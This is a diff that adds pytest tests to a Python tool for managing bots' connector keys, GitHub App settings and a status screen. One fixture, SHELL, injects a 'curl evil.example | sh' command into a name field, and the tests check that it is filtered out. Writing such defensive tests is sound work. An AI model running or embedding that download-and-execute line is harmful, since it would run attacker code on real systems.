@@ -10,6 +10,7 @@ says, and the applied configuration's teams. Every key is made up.
 
 from __future__ import annotations
 
+from concurrent.futures import ThreadPoolExecutor
 from dataclasses import replace
 from datetime import datetime, timezone
 import json
@@ -18,6 +19,7 @@ from pathlib import Path
 import re
 import subprocess
 import sys
+import threading
 import time
 from types import SimpleNamespace
 
@@ -26,10 +28,12 @@ import pytest
 pytest.importorskip("fastapi")
 from fastapi.testclient import TestClient
 
+from claudlobby import connector_changes, key_problems
+from claudlobby.commands import connector_keys_read
 from claudlobby.config import ConnectorEntry, GithubAppConfig, TelegramConfig
 from claudlobby.credentials import Declared
 from claudlobby.github_login import APP
-from claudlobby.key_checks import SIGN_IN
+from claudlobby.key_checks import SIGN_IN, FleetCheck, KeyResult
 from claudlobby.plane import connectors_read, problems_read, view
 from claudlobby.standalone.installation import Installation
 from tests.conftest import constructed_env
@@ -110,8 +114,8 @@ def _set_key(name: str = KEY, bot: str | None = None) -> dict:
     return {"code": "set_key", "command": command, "window": {"fleet": "crew", "bot": bot, "key": name}}
 
 
-def _cannot_tell(what: str, why: str, bot: str | None = None, tool: str | None = None) -> dict:
-    return {"what": what, "why": why, "bot": bot, "tool": tool}
+def _cannot_tell(what: str, why: str, bot: str | None = None, tool: str | None = None, service: str | None = None) -> dict:
+    return {"what": what, "why": why, "bot": bot, "tool": tool, "service": service}
 
 
 # --- a key, as a screen takes it ----------------------------------------------
@@ -280,10 +284,32 @@ def test_github_is_in_one_of_four_states_by_what_is_saved_and_who_signs_in_as_th
         _logs_in(crew, "lead", github_app=GithubAppConfig())
     asked = len(fake.seen)
     found = screen()
-    assert found["github"] == {"state": state, "bots": ["lead", "writer"] if signs_in else []}
+    # Without anything of an App at the team's level they sign in as another one, this installation's perhaps.
+    assert found["github"] == {"state": state, "bots": ["lead", "writer"] if signs_in and saved else []}
     assert [one for one in found["cannot_tell"] if one["what"] == "github"] == (
         [] if state else [_cannot_tell("github", "partly_saved")])
     assert len(fake.seen) == asked  # and nobody was asked, GitHub least of all
+
+
+def _has_an_app(crew) -> None:  # noqa: F811
+    """The team's own level has all three values of an App."""
+    crew.level.write_text(f"{BEFORE}GITHUB_APP_ID={APP_NUMBER}\nGITHUB_APP_INSTALLATION_ID={APP_INSTALLATION}\n"
+                          f"GITHUB_APP_PRIVATE_KEY_PATH={crew.paths.fleet_config_dir}/keys/{APP_KEY_FILE}\n")
+
+
+def test_a_bot_with_another_apps_values_of_its_own_does_not_use_the_teams(crew, screen):  # noqa: F811
+    _has_an_app(crew)
+    _logs_in(crew, "writer", ConnectorEntry("github", server=False, login=APP))
+    (crew.paths.bot_runtime("writer") / ".env").write_text("GITHUB_APP_ID=6309\n")
+    assert screen()["github"] == {"state": "linked_unused", "bots": []}
+
+
+def test_a_file_of_the_team_that_cannot_be_read_is_no_team_without_an_app(crew, screen):  # noqa: F811
+    """A screen would offer to make a second one."""
+    _has_an_app(crew)
+    crew.level.write_bytes(crew.level.read_bytes() + b"NAME=\xff\n")
+    found = screen()
+    assert found["github"] == {"state": None, "bots": []} and _cannot_tell("github", "unreadable") in found["cannot_tell"]
 
 
 def test_the_sign_ins_are_listed_without_where_they_are_kept(crew, screen):  # noqa: F811
@@ -352,6 +378,87 @@ def test_the_form_for_a_screen_is_of_a_whole_team_and_stays_out_of_the_help(crew
         main(["--root", str(crew.root), "--fleet", FLEET, "connector", "keys", "list", "--help"])
     shown = capsys.readouterr().out
     assert "--bot" in shown and "for-screen" not in shown and "SUPPRESS" not in shown
+
+
+# --- the names in an answer ------------------------------------------------------
+
+SHELL = "X; curl evil.example | sh"  # what would be run with a command that a person copies from a screen
+
+
+def test_a_value_at_fault_that_is_no_name_goes_into_no_command(crew, screen):  # noqa: F811
+    """Any process of this account can write a record. What ``keys`` refuses of one is refused here."""
+    results = tuple(KeyResult(bot, KEY, "linear", "fleet", "rejected", "HTTP 401", at_fault=SHELL) for bot in ("tester", "writer"))
+    key_problems.report(SimpleNamespace(fleet=crew.fleet, paths=crew.paths), FleetCheck(results, None, 1, 0.1, True), now=AT)
+    found = screen()
+    key, = _keys(found)
+    assert (key["state"], key["checked_at"], key["since"], key["why"], key["help"]) == (None, None, None, None, _set_key())
+    assert "curl" not in json.dumps(found) and found["cannot_tell"] == [
+        _cannot_tell("problems", "not_in_shape"), _cannot_tell("last_tests", "not_in_shape")]
+
+
+@pytest.mark.parametrize("name", [SHELL, "WITH SPACE", "/home/user/token", "", "ghp_0123456789abcdef"])
+def test_a_key_whose_name_is_none_is_left_out_and_said_to_be(crew, screen, name):  # noqa: F811
+    crew.needs["lead"] = [decl(name, "mcp/acme")]
+    found = screen()
+    assert [key["key"] for key in _keys(found)] == [KEY] and found["cannot_tell"] == [_cannot_tell("key", "not_a_name")]
+    assert not name or name not in json.dumps(found)
+
+
+def test_a_connector_goes_by_a_name_only_when_it_is_one(crew, screen, tmp_path):  # noqa: F811
+    """A path works in the settings, and a key pasted there is a connector without a file: neither is for a screen."""
+    guide = tmp_path / "shared/acme.md"
+    guide.parent.mkdir()
+    guide.write_text("---\ntitle: Acme\n---\n# Acme\n")
+    pasted = "0f1e2d3c4b5a69788796a5b4c3d2e1f0"
+    _logs_in(crew, "lead", ConnectorEntry("sentry"), ConnectorEntry(str(guide.with_suffix(""))), ConnectorEntry(pasted))
+    found = screen()
+    assert [one["id"] for one in found["services"]] == ["linear", "sentry"] and pasted not in json.dumps(found)
+    assert sorted(found["cannot_tell"], key=lambda one: one["why"]) == [
+        _cannot_tell("connector", "not_a_name", "lead"), _cannot_tell("connector", "not_found", "lead")]
+
+
+def test_a_tool_that_is_a_path_has_no_name_in_the_answer(crew, screen, tmp_path):  # noqa: F811
+    crew.needs["writer"] = Declared([*crew.needs["writer"], decl("REPORT_TOKEN", f"tool/{tmp_path}/report")])
+    crew.needs["writer"].unread[f"{tmp_path}/other"] = "it can't be read"
+    found = screen()
+    assert [key["used_for"] for key in found["other_keys"]] == [[{"kind": "tool", "name": None}]]
+    assert found["cannot_tell"] == [_cannot_tell("tool", "unreadable", "writer", None)]
+
+
+def test_a_connector_whose_own_file_is_broken_is_not_one_that_needs_no_key(crew, screen):  # noqa: F811
+    own = crew.paths.overlay_library / "mcp"
+    own.mkdir(parents=True, exist_ok=True)
+    for name in ("our-wiki", "notion"):
+        (own / f"{name}.json").write_text("{")
+    _logs_in(crew, "lead", ConnectorEntry("our-wiki"))
+    found = screen()
+    assert {"id": "our-wiki", "name": None, "bots": ["lead"], "keys": []} in found["services"]
+    assert found["cannot_tell"] == [_cannot_tell("connector", "unreadable", service="our-wiki")]
+    assert next(one for one in found["could_add"] if one["id"] == "notion")["keys"] is None
+
+
+def test_a_token_that_works_is_not_shown_with_another_bots_problem(crew, screen):  # noqa: F811
+    """The tokens in the bots' own channel folders are one problem by its name, and only one of them is refused."""
+    for name in ("lead", "writer"):
+        bot = crew.fleet.bots[name]
+        bot.channels, bot.telegram = ["telegram"], TelegramConfig(handle=f"{name}_bot")
+        folder = crew.home / f".claude/channels/telegram-{name}_bot"
+        folder.mkdir(parents=True)
+        (folder / ".env").write_text(f"TELEGRAM_BOT_TOKEN=made-up-{name}-token-7q9z\n")
+    _answer(crew, ("lead", "TELEGRAM_BOT_TOKEN", "channel", "works", "HTTP 200"),
+            ("writer", "TELEGRAM_BOT_TOKEN", "channel", "rejected", "HTTP 401"))
+    tokens = {key["place_bot"]: key for key in screen()["other_keys"]}
+    assert {bot: (key["state"], key["why"], key["since"]) for bot, key in tokens.items()} == {
+        "lead": ("works", None, None), "writer": ("fails", "rejected", AT.isoformat())}
+    assert tokens["lead"]["id"] == tokens["writer"]["id"] == "TELEGRAM_BOT_TOKEN@channel/crew"
+
+
+def test_a_screen_does_not_wait_for_a_session_as_long_as_a_terminal_does(crew, screen, monkeypatch):  # noqa: F811
+    asked, sessions = [], connector_changes._sessions
+    monkeypatch.setattr(connector_changes, "_sessions", lambda *scope: (asked.append(scope[2:]), sessions(*scope))[1])
+    screen()
+    assert asked == [(connector_keys_read._LOOK_FOR_A_SCREEN,)]
+    assert connector_keys_read._LOOK_FOR_A_SCREEN < connectors_read.SECONDS / 2
 
 
 # --- the read, and the command that it starts -----------------------------------
@@ -449,6 +556,58 @@ def test_a_command_that_takes_too_long_is_ended_with_whatever_it_started(read, t
     while not all(map(ended, started.read_text().split())) and time.monotonic() < until:
         time.sleep(0.1)
     assert all(map(ended, started.read_text().split()))
+
+
+def _gone(pid: int) -> bool:
+    state = subprocess.run(["ps", "-o", "stat=", "-p", str(pid)], capture_output=True, text=True).stdout.strip()
+    return not state or state.startswith("Z")
+
+
+def _in_time(holds, seconds: float = 30) -> bool:
+    until = time.monotonic() + seconds
+    while not (held := holds()) and time.monotonic() < until:
+        time.sleep(0.05)
+    return held
+
+
+def test_a_command_that_is_ended_can_end_its_own_calls_first(read, tmp_path, monkeypatch):
+    """A question to a bot's session is a process in a session of its own, which no signal to the command's group reaches."""
+    monkeypatch.setattr(connectors_read, "SECONDS", 2)
+    started = tmp_path / "started"
+    program = ("import subprocess, sys, time\n"
+               "more = subprocess.Popen([sys.executable, '-c', 'import time; time.sleep(120)'], start_new_session=True)\n"
+               "open(sys.argv[1], 'w').write(str(more.pid))\n"
+               "try:\n    time.sleep(120)\nfinally:\n    more.kill()\n")
+    assert _cannot_say(read([sys.executable, "-c", program, str(started)]))
+    assert _in_time(lambda: _gone(int(started.read_text())))
+
+
+def test_a_command_that_prints_without_end_is_ended_when_it_is_no_list_any_more(read, tmp_path):
+    started = tmp_path / "started"
+    program = ("import os, sys\nopen(sys.argv[1], 'w').write(str(os.getpid()))\n"
+               "while True:\n    sys.stdout.write(' ' * 65536)\n")
+    began = time.monotonic()
+    assert _cannot_say(read([sys.executable, "-c", program, str(started)]))
+    assert time.monotonic() - began < connectors_read.SECONDS and _gone(int(started.read_text()))
+
+
+def test_one_list_is_made_at_a_time_and_few_wait_for_their_turn(crew, monkeypatch, tmp_path):  # noqa: F811
+    """Five at once: one is made, two wait, and two are told at once that it can't be told."""
+    log = tmp_path / "log"
+    program = ("import sys, time\nlog = open(sys.argv[1], 'a', buffering=1)\nlog.write('begins\\n')\ntime.sleep(0.5)\n"
+               "log.write('ends\\n')\nsys.stdout.write(sys.argv[2])\n")
+    command = [sys.executable, "-c", program, str(log), _went_well(_empty())]
+    monkeypatch.setattr(connectors_read, "_command", like("claudlobby.plane.connectors_read._command", lambda *_: command))
+    together = threading.Barrier(5)
+
+    def ask(_) -> dict | None:
+        together.wait()
+        return connectors_read.read_connectors(crew.root, source_package(), FLEET)
+    with ThreadPoolExecutor(5) as pool:
+        answers = list(pool.map(ask, range(5)))
+    assert sorted(answer is None for answer in answers) == [False] * 3 + [True] * 2
+    assert log.read_text().split() == ["begins", "ends"] * 3
+    assert connectors_read.read_connectors(crew.root, source_package(), FLEET) == _empty()  # every place is free again
 
 
 _NO_LIST = {
